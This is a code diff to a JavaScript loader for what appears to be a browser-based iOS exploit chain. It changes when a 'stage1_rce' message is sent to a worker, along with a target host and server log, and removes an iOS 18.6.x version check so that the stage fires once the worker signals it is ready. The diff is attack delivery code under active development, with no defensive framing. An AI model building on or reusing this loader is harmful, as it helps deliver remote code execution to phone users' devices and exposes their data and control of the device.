@@ -129,6 +129,17 @@ print("[LOADER] workerBlobUrl=" + workerBlobUrl);
         const data = e.data;
         print("[LOADER] message from worker: " + (data ? JSON.stringify(data).substring(0, 200) : "null"));
         switch (data.type) {
+            case 'ready':
+            {
+                print("[LOADER] Worker ready! Sending stage1_rce...");
+                worker.postMessage({
+                    type: 'stage1_rce',
+                    desiredHost,
+                    randomValues,
+                    SERVER_LOG
+                });
+                break;
+            }
             case 'redirect':
             {
                 doRedirect();
@@ -203,16 +214,8 @@ print("[LOADER] workerBlobUrl=" + workerBlobUrl);
         }
         let desiredHost = "";
         desiredHost = localHost;
-            if(ios_version == '18,6' || ios_version == '18,6,1' || ios_version == '18,6,2')
-            {
-                worker.postMessage({
-                    type: 'stage1_rce',
-                    desiredHost,
-                    randomValues,
-                    SERVER_LOG
-                });
-            }
-            else 
+            // stage1_rce is now sent in response to Worker's 'ready' message (see message_handler)
+            print("[LOADER] Waiting for Worker ready signal...");
             {
         var attempt = new check_attempt();
         attempt.start().then((result) => {
